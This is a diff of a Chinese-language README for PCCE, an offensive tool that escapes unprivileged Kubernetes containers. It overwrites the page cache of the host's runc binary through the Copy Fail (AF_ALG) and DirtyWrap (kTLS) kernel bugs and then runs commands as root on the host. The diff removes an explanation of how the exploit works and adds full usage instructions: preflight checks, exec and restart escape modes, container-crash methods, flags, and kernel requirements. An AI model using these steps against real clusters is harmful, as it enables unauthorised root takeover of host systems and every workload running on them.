@@ -1,114 +1,111 @@
 # PCCE — Page Cache Container Escape
 
-利用 Linux 内核 Copy Fail 漏洞（CVE-2026-31431），通过覆写 page cache 在容器内实现宿主机 root 代码执行。不修改磁盘文件，不需要任何特权。
+利用 Linux page cache 写漏洞，从普通容器逃逸并在宿主机以 root 执行命令。只修改内存 page cache，不修改磁盘文件。
 
-## 原理
+支持两种写原语：
 
-Copy Fail 允许通过 AF_ALG splice 向内核 page cache 写入任意 4 字节，而不修改磁盘文件。PCCE 利用这个原语：
-
-1. 将容器内目标二进制的 page cache 覆写为 `#!/proc/self/exe`，使内核递归调用 `/proc/self/exe`（即宿主机的 runc）
-2. 通过 `/proc/<pid>/exe` 拿到 runc 的 fd，覆写其 page cache 为 payload（`#!/bin/bash\n<cmd>`）
-3. 下次宿主机调用 runc 时，内核读取被篡改的 page cache，以 root 执行 payload
-4. payload 执行后自动 drop page cache，runc 恢复正常
-
-## 两种模式
-
-### exec 模式
-
-覆写 exec target（默认 `/bin/sh`），等待 `kubectl exec` 触发 runc 进入容器，捕获 runc fd 并覆写。
-
-```
-pcce exec --cmd 'id > /tmp/pwned'
-```
-
-触发方式：
-- Pod 配置 `livenessProbe: exec`（自动，每 5 秒）
-- 手动 `kubectl exec <pod> -- <cmd>`
-
-### restart 模式
-
-覆写动态链接器（ld.so）为 injector，覆写容器入口点为 shebang，然后 crash 容器。重启时内核加载 injector，injector 再覆写 runc page cache 为 payload。
-
-```
-pcce restart --cmd 'id > /tmp/pwned'
-```
-
-不需要外部触发，exploit 自己 crash 容器后等待 kubelet 重启。
-
-## Preflight 检查
-
-```
-pcce restart --preflight --cmd 'true'
-```
-
-输出逃逸可行性判定：
-
-```
-[+] ESCAPE: viable (restart)                       # 绿色
-[+] ESCAPE: viable (exec only)                     # 绿色
-[-] ESCAPE: not viable                             # 红色
-```
-
-判定逻辑：
-- Copy Fail 不可用 → 不可行
-- 动态链接器存在 → restart 可行
-- 动态链接器不存在，当前 root → 可创建 placeholder，restart 可行
-- 动态链接器不存在，非 root，有 SUID → 提权后创建，restart 可行
-- 都不行 → fallback 到 exec only
-
-## Crash 方法
-
-按顺序尝试：
-
-| 方法 | 原理 |
-|---|---|
-| cgroup-kill | 写 `1` 到 cgroup v2 的 `cgroup.kill` |
-| sigint | 发 SIGINT 给 PID 1（多数 init 进程会干净退出） |
-| sigkill | 发 SIGKILL 给 PID 1（内核保护，通常无效） |
-| kill-all | 杀所有非自身非目标进程 |
-| oom | 拉高目标 oom_score_adj，耗尽内存触发 OOM killer |
+- **DirtyWrap**（CVE-2026-145930，kTLS）
+- **Copy Fail**（CVE-2026-31431，AF_ALG）
 
 ## 构建
 
 ```bash
-make                  # 构建 injector + pcce
-make verify           # 构建并检查产物（marker、payload len、ELF）
-CROSS_PREFIX=x86_64-linux-gnu- make  # 交叉编译
+make
+make verify
 ```
 
-需要 `gcc` / `ld`（或交叉工具链）和 `go 1.22+`。
+需要 `gcc`/`ld`（或交叉工具链）和 Go 1.22+。
 
-## 前置条件
+## 使用
 
-- 内核 < 6.12（存在 Copy Fail 漏洞）
-- restart 模式需要 runc 动态链接（有 PT_INTERP）
-- 不需要 privileged、hostPID、hostNetwork、capabilities
+### 1. 探测
 
-## 项目结构
+```bash
+# 查看写原语
+pcce primitive list
+pcce primitive probe auto
 
+# 检查逃逸可行性
+pcce preflight --mode exec
+pcce preflight --mode restart
 ```
-cmd/pcce/            # Go 主程序
-  cli.go             # 参数解析
-  crash.go           # 容器崩溃方法
-  elf_interp.go      # ELF PT_INTERP 读取
-  entrypoint.go      # 容器入口点解析
-  escape_assessment  # 逃逸可行性判定
-  exec_mode.go       # exec 模式
-  restart_mode.go    # restart 模式
-  linker.go          # 动态链接器选择与创建
-  payload.go         # payload 构造与 injector patch
-  write_targets.go   # page cache 写入
-internal/copyfail/   # Copy Fail 写原语
-injector.c           # C injector（纯 syscall，单 RWX LOAD 段）
-doc/                 # 部署 demo 和流程图
+
+### 2. 执行逃逸
+
+```bash
+# 先看计划，不修改任何 page cache
+pcce escape exec --dry-run --cmd 'id > /tmp/pwned'
+
+# exec 模式
+pcce escape exec --cmd 'id > /tmp/pwned'
+
+# restart 模式
+pcce escape restart --cmd 'id > /tmp/pwned'
 ```
+
+`exec` 模式需要外部触发一次 runc exec：Pod 配置 `livenessProbe: exec`，或手动执行：
+
+```bash
+kubectl exec <pod> -- /bin/sh -c true
+```
+
+`restart` 模式会先调度停止容器并等待 kubelet 重启，不需要外部触发。
+
+### 常用参数
+
+| 参数 | 说明 |
+|---|---|
+| `--cmd, -c` | 宿主机 root 要执行的命令 |
+| `--primitive` | `auto`（默认，先 Copy Fail 后 DirtyWrap）、`copyfail`、`dirtywrap` |
+| `--target, -t` | exec 模式覆盖的目标，默认 `/bin/sh` |
+| `--timeout` | exec 等待触发的时间；restart 等待容器退出的时间 |
+| `--no-restore` | 不自动执行 `drop_caches` 恢复 page cache |
+| `--via-linker` | 强制使用 loader-assisted exec 路线 |
+| `--dry-run` | 只输出计划 |
+| `-o, --output` | `text`（默认）、`json`、`yaml` |
+| `--color` | `auto`（默认）、`always`、`never` |
+| `-v` | 输出详细诊断 |
+
+示例：
+
+```bash
+pcce escape exec --primitive dirtywrap --cmd 'id > /tmp/pwned' --timeout 60s
+pcce escape restart --cmd 'id > /tmp/pwned'
+pcce preflight --mode restart -o json
+```
+
+兼容旧命令：
+
+```bash
+pcce exec --cmd 'id > /tmp/pwned'
+pcce restart --cmd 'id > /tmp/pwned'
+pcce restart --preflight
+```
+
+其它命令：`pcce version`、`pcce injector verify`、`pcce plugin list`。外部 `pcce-<name>` 可执行文件可通过 `pcce <name>` 调用。
+
+## 自动路线选择
+
+- 容器有可用 glibc 动态链接器：exec 直接捕获 runc；restart 走正常重启链
+- 容器没有动态链接器路径（Alpine/musl/distroless）：
+  - 工具自动创建运行时 placeholder `/lib64/ld-linux-x86-64.so.2`
+  - exec 自动走 loader-assisted 路线：写 injector 到 placeholder page cache，覆写目标 shebang，触发时由动态 runc 加载 injector
+  - restart 如果发现 placeholder 位于临时 rootfs、重启后会丢失，会自动改走不重启容器的 exec 路线
+- 路径不可写（例如非 root 且根文件系统只读）时，preflight 会提醒环境限制
+
+## 注意事项
+
+- DirtyWrap 需要内核存在 CVE-2026-145930 且 `tls` 模块可用
+- Copy Fail 需要内核存在 CVE-2026-31431 且 AF_ALG `authencesn` 可用
+- restart 需要宿主机 runc 动态链接；静态 runc 请用 exec 模式
+- 旧内核（< 6.5）DirtyWrap 走 race 路径，写 13KB injector 需要数分钟
+- loader-assisted 路线请用手动 `kubectl exec` 触发，或给 `livenessProbe exec` 设置 `timeoutSeconds >= 30`；默认 1 秒超时可能打断 injector 写入
+- 容器不需要 privileged、hostPID、hostNetwork 或额外 capabilities
 
 ## 恢复
 
-攻击只修改 page cache，不修改磁盘。恢复方式：
+payload 默认自动执行恢复。手动恢复：
 
 ```bash
 echo 3 > /proc/sys/vm/drop_caches
 ```
-
-payload 默认自动追加 drop_caches（`--no-restore` 禁用）。
